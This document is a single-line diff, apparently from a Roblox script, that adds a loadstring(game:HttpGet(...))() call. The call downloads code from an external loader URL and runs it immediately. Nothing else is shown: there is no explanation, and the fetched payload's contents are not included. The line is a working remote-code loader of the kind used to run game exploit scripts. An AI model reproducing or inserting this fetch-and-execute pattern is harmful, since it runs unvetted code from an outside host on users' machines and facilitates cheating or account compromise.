@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.jnkie.com/api/v1/loaders/public/10f3db66cec5cfe75fe8f2e5061dd865963792b2d0007238ff7d07af3d342bf0/download"))()
